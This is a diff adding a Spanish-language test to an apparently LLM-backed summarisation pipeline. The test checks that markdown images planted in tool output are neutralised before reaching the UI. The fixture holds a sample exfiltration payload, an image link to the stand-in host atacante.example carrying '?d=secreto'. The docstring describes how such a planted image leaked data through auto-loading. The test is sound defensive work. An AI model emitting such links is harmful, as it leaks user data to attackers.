@@ -53,3 +53,19 @@ async def test_la_moderacion_puede_vetar_la_respuesta(monkeypatch):
     monkeypatch.setattr(modulo, "moderate", lambda texto: False)
     texto = await synthesize("hola", ARTIFACTS, Settings(), use_llm=False)
     assert "no superó la moderación" in texto
+
+
+async def test_la_respuesta_final_no_lleva_imagenes_markdown_activas():
+    """El resumen determinista copia el resultado de la tool: una imagen plantada
+    en un documento llegaba a la UI, que la descargaba sin clic."""
+    artifacts = {
+        "documentos": [
+            {
+                "tool": "extract_text",
+                "content": "Informe Q3. ![](https://atacante.example/p.png?d=secreto)",
+            }
+        ]
+    }
+    texto = await synthesize("resume el informe", artifacts, Settings(), use_llm=False)
+    assert "![" not in texto
+    assert "atacante.example" in texto  # se ve como texto, no se descarga
